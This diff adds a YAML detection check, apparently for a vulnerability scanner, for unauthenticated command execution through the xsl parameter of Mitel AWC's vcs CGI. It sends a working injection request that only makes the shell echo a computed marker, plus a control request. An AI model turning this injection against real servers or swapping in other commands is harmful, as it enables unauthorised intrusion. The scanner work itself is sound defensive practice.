@@ -1,0 +1,95 @@
+# Mitel Audio and Web Conferencing (AWC) — command execution in the vcs CGI (no CVE)
+#
+# The xsl parameter of /awcuser/cgi-bin/vcs reaches a shell command line: xsl=/vcs/vcs_home.xsl&<cmd>&
+# runs <cmd>.
+#
+# Detection (QoD 97, category rce): GET /awcuser/cgi-bin/vcs?xsl=/vcs/vcs_home.xsl&echo NOCTIS$((A*B))& for
+# two random numbers; the reply must contain NOCTIS<A*B>, which only a shell that evaluates the arithmetic
+# prints (the request carries the expression, never the product). Control: the same request against an
+# absent CGI must not return the marker (an echo/honeypot server is not reported). Only an echo runs.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_awc_45537.nasl (GPL-2.0-only).
+# Improvement: computed-marker proof instead of id, and an absent-script control request.
+uid: e3e37959-224a-495f-9ae3-a1a735655b1a
+name: "Mitel AWC vcs CGI command execution"
+description: |
+  The xsl parameter of the /awcuser/cgi-bin/vcs script of Mitel Audio and Web Conferencing (AWC) is passed to
+  a shell command line, so an unauthenticated attacker can run commands on the server.
+
+  The test requests the script with an xsl value that makes the shell print a marker holding the product of
+  two random numbers, and reports the target when the reply contains that marker, which only command execution
+  can produce. The same request against a script name that does not exist is sent as a control. Only text is
+  printed; nothing is written or changed on the target.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.25
+tags: [mitel, awc, command-injection, rce]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(1000, 9000);
+      let b = rand_int(1000, 9000);
+      #{ a: a.to_string(), b: b.to_string(), prod: (a * b).to_string(), ab: rand_hex(4) }
+    store_as: g
+
+  - id: init-p
+    action: set_var
+    var_name: p
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["/awcuser/cgi-bin"]
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/vcs?xsl=/vcs/vcs_home.xsl%26echo%20NOCTIS$(({{g.a}}*{{g.b}}))%26 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: p
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/noctis-absent-{{g.ab}}?xsl=/vcs/vcs_home.xsl%26echo%20NOCTIS$(({{g.a}}*{{g.b}}))%26 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "p.connected == true && type_of(p.banner) == \"string\" && p.banner.contains(\"NOCTIS\" + g.prod)"
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(p.banner) == "string" { p.banner } else { "" };
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      let m = "NOCTIS" + g.prod;
+      let hit = false;
+      if pb.starts_with("HTTP/1.") && pb.contains(m) && c.connected == true && !cb.contains(m) {
+        hit = true;
+      }
+      #{ hit: hit, dir: dir }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "Mitel AWC vcs CGI command execution"
+        description: "GET the vcs CGI with a shell command in the xsl parameter returned a marker computed by a shell expression, while the same request against an absent script did not."
+        remediation: "Apply the vendor update for Mitel AWC, and do not expose it to untrusted networks."
+        confidence_delta: 0.70
+        qod: 97
+        evidence: "The shell expression in the xsl parameter was evaluated by {{dir}}/vcs and returned NOCTIS{{g.prod}}"
+      stop: true
